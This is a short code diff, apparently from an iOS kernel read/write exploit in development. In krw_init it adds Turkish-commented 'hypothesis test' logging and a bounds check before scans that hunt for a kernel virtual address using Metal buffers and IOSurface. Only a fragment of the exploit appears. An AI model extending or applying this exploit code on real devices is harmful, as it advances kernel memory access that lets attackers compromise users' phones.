@@ -1608,6 +1608,28 @@ int krw_init(void) {
                      (unsigned long long)gLastWords[2], (unsigned long long)gLastWords[3],
                      (unsigned long long)gLastWords[4], (unsigned long long)gLastWords[5]);
 
+        /* --- HIPOTEZ TESTI BASLANGICI --- */
+        uint64_t w2 = gLastWords[2];
+        uint64_t hypotheticalAddr = ga + w2;
+        uintptr_t baseAddr = (uintptr_t)base;
+        uintptr_t baseEnd = baseAddr + (uintptr_t)alloc;
+        BOOL isInside = (baseAddr != 0 && alloc > 0 &&
+                         hypotheticalAddr >= baseAddr &&
+                         hypotheticalAddr < baseEnd) ? YES : NO;
+
+        if (strcmp(var.tag, "BGRA_128x128_8k") == 0 || strcmp(var.tag, "RGBA_256x64_8k") == 0) {
+            observer_log(@"[Hypothesis] Var=%s | w2=0x%llx | Shared_w2_Check=TRUE",
+                         var.tag, (unsigned long long)w2);
+        }
+
+        observer_log(@"[Hypothesis_Test] Var=%s | Ga=0x%llx | w2=0x%llx | HypoAddr=0x%llx | Inside_Alloc=%d",
+                     var.tag ? var.tag : "unknown",
+                     (unsigned long long)ga,
+                     (unsigned long long)w2,
+                     (unsigned long long)hypotheticalAddr,
+                     isInside ? 1 : 0);
+        /* --- HIPOTEZ TESTI BITISI --- */
+
         if (cand != 0 && foundKva == 0) foundKva = cand;
 
         id<MTLBuffer> tmpBuf = nil;
@@ -1621,10 +1643,18 @@ int krw_init(void) {
         if (ga != 0 && tmpBuf && alloc >= sizeof(uint64_t)) {
             uint64_t pattern = 0x4142434445464748ULL;
             memcpy(base, &pattern, sizeof(pattern));
-            uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc, span);
-            if (foundKva == 0 && scannedKva != 0) foundKva = scannedKva;
-            uint64_t bndKva = scan_boundary_neighbors(tmpBuf, base, alloc, span);
-            if (foundKva == 0 && bndKva != 0) foundKva = bndKva;
+
+            if (isInside) {
+                uint64_t scannedKva = scan_window_deltas(tmpBuf, base, alloc, span);
+                if (foundKva == 0 && scannedKva != 0) foundKva = scannedKva;
+                uint64_t bndKva = scan_boundary_neighbors(tmpBuf, base, alloc, span);
+                if (foundKva == 0 && bndKva != 0) foundKva = bndKva;
+            } else {
+                observer_log(@"[Hypothesis_Test] Skip Scan: HypoAddr 0x%llx is OUTSIDE alloc bounds (0x%llx..0x%llx).",
+                             (unsigned long long)hypotheticalAddr,
+                             (unsigned long long)baseAddr,
+                             (unsigned long long)baseEnd);
+            }
         }
 
         if (gSurf) CFRelease(gSurf);
